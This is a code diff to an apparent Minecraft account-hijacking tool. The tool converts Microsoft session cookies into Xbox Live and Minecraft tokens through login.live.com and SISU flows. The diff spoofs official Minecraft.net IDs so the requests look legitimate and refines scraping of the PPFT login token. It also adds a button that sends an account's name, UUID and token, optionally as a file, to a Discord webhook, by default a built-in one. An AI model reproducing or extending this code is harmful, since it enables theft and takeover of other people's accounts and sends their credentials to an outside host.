@@ -1846,7 +1846,7 @@ def _extract_http200_next_step(body, current_url):
 
     # 3b. Modern Microsoft login.live.com JS ServerData / $Config handling
     m_post = re.search(r'"urlPost"\s*:\s*"([^"]+)"', body)
-    m_ppft = re.search(r'name=\?"PPFT\?"[^>]*value=\?"([^"\]+)', body)
+    m_ppft = re.search(r'name=\\?"PPFT\\?"[^>]*value=\\?"([^"\\]+)', body)
     if not m_ppft:
         m_ppft = re.search(r'"sFT"\s*:\s*"([^"]+)"', body)
     m_pgid = re.search(r'"pgid"\s*:\s*"([^"]+)"', body)
@@ -1958,15 +1958,18 @@ def _exchange_rps_to_mc_xsts(rps_token):
     return x_uhs, j["Token"]
 
 
-def _run_sisu_pass(jar, strip_nopa=True):
+def _run_sisu_pass(jar, strip_nopa=True, official_ids=True):
     """Execute the SISU -> login.live.com -> redirect/form chain using the given _HopCookieJar."""
     ua = COOKIE_FIREFOX_UA
+    cobrand_id = "8058f65d-ce06-4c30-9559-473c9275a65d" if official_ids else str(uuid.uuid4())
+    tid_val = "896928775" if official_ids else _random_digit_str(9)
+    aid_val = "1142970254" if official_ids else _random_digit_str(10)
     xbox_url = (
         f"https://sisu.xboxlive.com/connect/XboxLive/?state=login"
-        f"&cobrandId={uuid.uuid4()}"
-        f"&tid={_random_digit_str(9)}"
+        f"&cobrandId={cobrand_id}"
+        f"&tid={tid_val}"
         f"&ru=https://www.minecraft.net/en-us/login"
-        f"&aid={_random_digit_str(10)}"
+        f"&aid={aid_val}"
     )
 
     # Step 1: SISU connect
@@ -2118,9 +2121,10 @@ def _run_direct_oauth_rps(jar, client_id):
 
 def cookie_xbox_auth(msauth_cookie, all_cookies=None):
     """Multi-pass Microsoft Cookie -> Xbox Live -> Minecraft XSTS engine:
-      Pass 1: Clean auth-only cookies (strips stale MSPRequ/OParams/uaid) via SISU.
-      Pass 2: Direct login.live.com OAuth2 RPS (Minecraft Launcher + Xbox client IDs).
-      Pass 3: Full Netscape jar via SISU (strip_nopa=True and False).
+      Pass 1: Clean __Host-MSAAUTHP via official Minecraft.net SISU IDs.
+      Pass 2: Clean auth-only cookies (strips stale MSPRequ/OParams/uaid) via SISU.
+      Pass 3: Direct login.live.com OAuth2 RPS (Minecraft Launcher + Xbox client IDs).
+      Pass 4: Filtered full Netscape jar via SISU (strip_nopa=True and False).
     """
     last_err = None
     _STALE_NAMES = {"msprequ", "oparams", "uaid", "nap", "anon"}
@@ -2143,16 +2147,16 @@ def cookie_xbox_auth(msauth_cookie, all_cookies=None):
             if nl not in _STALE_NAMES:
                 filtered_all.append(c)
 
-    # Pass 1: __Host-MSAAUTHP only via SISU
+    # Pass 1: __Host-MSAAUTHP only via official Minecraft.net SISU IDs
     try:
-        return _run_sisu_pass(_HopCookieJar(clean_seed), strip_nopa=True)
+        return _run_sisu_pass(_HopCookieJar(clean_seed), strip_nopa=True, official_ids=True)
     except LoginError as err1:
         last_err = err1
 
     # Pass 2: Clean auth-only cookies via SISU
     if len(auth_only_seed) > len(clean_seed):
         try:
-            return _run_sisu_pass(_HopCookieJar(auth_only_seed), strip_nopa=True)
+            return _run_sisu_pass(_HopCookieJar(auth_only_seed), strip_nopa=True, official_ids=True)
         except LoginError as err2:
             last_err = err2
 
@@ -2167,7 +2171,7 @@ def cookie_xbox_auth(msauth_cookie, all_cookies=None):
     if filtered_all:
         for sn in (True, False):
             try:
-                return _run_sisu_pass(_HopCookieJar(filtered_all), strip_nopa=sn)
+                return _run_sisu_pass(_HopCookieJar(filtered_all), strip_nopa=sn, official_ids=False)
             except LoginError as err4:
                 last_err = err4
 
@@ -4839,6 +4843,36 @@ def main(page: ft.Page):
 
             threading.Thread(target=_w, daemon=True).start()
 
+        def _test_cookie_wh(e):
+            cu = (cookie_wh_input.value or "").strip() or INBUILT_COOKIE_WEBHOOK_URL
+            if not cu.startswith("http"):
+                toast("Enter a valid cookie webhook URL first.", "#D97706")
+                return
+            for k, tf in emoji_inputs.items():
+                val = (tf.value or "").strip()
+                if val:
+                    cv2_emojis[k] = val
+            toast("Sending Cookie CV2 test panel...")
+
+            def _w():
+                ok, msg = send_discord_cv2_webhook(
+                    cu,
+                    category="Cookie CV2 Webhook Test",
+                    display_name=cookie_session.get("name") or "Steve",
+                    account_id=cookie_session.get("uuid") or "8667ba71-b85a-4004-af54-457a9734eed7",
+                    token=cookie_session.get("token") or "TEST_COOKIE_MC_TOKEN_PREVIEW",
+                    account_status="Cookie Webhook Verified",
+                    hyp_res=session["results"]["Hypixel"],
+                    don_res=session["results"]["DonutSMP"],
+                    capes=cookie_session.get("capes") or ["Migrator"],
+                    donut_stats=cookie_session.get("donut") or session["donut"],
+                    emojis=cv2_emojis,
+                    attach_token_file=bool(tok_file_sw.value),
+                )
+                toast(msg, "#059669" if ok else "#DC2626")
+
+            threading.Thread(target=_w, daemon=True).start()
+
         def _save_emojis(e):
             for k, tf in emoji_inputs.items():
                 val = (tf.value or "").strip()
@@ -4969,7 +5003,8 @@ def main(page: ft.Page):
                             ft.Row(
                                 [
                                     ft.ElevatedButton("Save", icon=ICONS.SAVE, bgcolor=th["accent"], color="#FFFFFF", expand=True, on_click=_save_wh),
-                                    ft.ElevatedButton("Test CV2", icon=ICONS.SEND, bgcolor=th["accent_soft"], color=th["accent"], expand=True, on_click=_test_wh),
+                                    ft.ElevatedButton("Test Token", icon=ICONS.SEND, bgcolor=th["accent_soft"], color=th["accent"], expand=True, on_click=_test_wh),
+                                    ft.ElevatedButton("Test Cookie", icon=ICONS.KEY, bgcolor="#1F10B981", color="#10B981", expand=True, on_click=_test_cookie_wh),
                                 ],
                                 spacing=10,
                             ),
